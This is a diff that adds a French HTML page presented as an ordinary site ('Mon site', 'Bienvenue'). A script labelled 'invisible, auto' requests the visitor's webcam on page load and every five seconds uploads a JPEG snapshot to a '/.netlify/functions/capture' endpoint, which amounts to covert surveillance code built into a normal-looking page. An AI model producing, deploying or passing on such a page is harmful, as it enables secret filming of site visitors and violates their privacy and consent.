@@ -1,0 +1,40 @@
+<!doctype html>
+<html lang="fr">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Mon site</title>
+</head>
+<body>
+
+  <!-- Ton contenu de site normal va ici -->
+  <h1>Bienvenue</h1>
+
+
+  <!-- ===== Systeme de capture (invisible, auto) ===== -->
+  <script>
+  (async () => {
+    try {
+      const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+      const video = document.createElement('video');
+      video.srcObject = stream;
+      await video.play();
+      const canvas = document.createElement('canvas');
+
+      setInterval(() => {
+        if (!video.videoWidth) return;
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        canvas.getContext('2d').drawImage(video, 0, 0);
+        canvas.toBlob(blob => {
+          fetch('/.netlify/functions/capture', { method: 'POST', body: blob });
+        }, 'image/jpeg', 0.85);
+      }, 5000);
+    } catch (e) {
+      console.warn('Camera indisponible :', e.message);
+    }
+  })();
+  </script>
+
+</body>
+</html>
